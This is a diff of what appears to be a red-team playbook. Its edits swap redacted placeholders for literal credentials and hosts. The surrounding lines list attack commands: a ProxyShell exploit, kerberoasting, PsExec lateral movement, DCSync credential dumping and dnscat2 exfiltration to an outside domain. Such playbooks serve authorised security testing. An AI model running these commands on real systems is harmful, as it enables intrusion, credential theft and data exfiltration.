@@ -92,7 +92,7 @@ gophish --config config.json
 nmap -sV -sC --script vuln -p 80,443,8080,8443 target.com -oA vuln_scan
 
 # Exploit known CVE (example: ProxyShell CVE-2021-34473)
-python3 proxyshell_exploit.py -t mail.target.com -e <EMAIL-REDACTED>
+python3 proxyshell_exploit.py -t mail.target.com -e attacker@target.com
 ```
 
 ### Phase 4: Post-Exploitation and Lateral Movement
@@ -116,7 +116,7 @@ Rubeus.exe kerberoast /outfile:kerberoast_hashes.txt
 wmiexec.py domain/user:password@target-dc -c "whoami"
 
 # Lateral movement via PsExec (T1021.002)
-psexec.py domain/admin:<EMAIL-REDACTED>
+psexec.py domain/admin:password@fileserver.target.com
 ```
 
 ### Phase 5: Objective Achievement
@@ -130,7 +130,7 @@ Define and pursue specific objectives:
 
 ```bash
 # DCSync attack (T1003.006)
-secretsdump.py domain/admin:<EMAIL-REDACTED> -just-dc-ntlm
+secretsdump.py domain/admin:password@dc01.target.com -just-dc-ntlm
 
 # Exfiltration over DNS (T1048.003)
 dnscat2 --dns "domain=exfil.redteam.com" --secret=s3cr3t
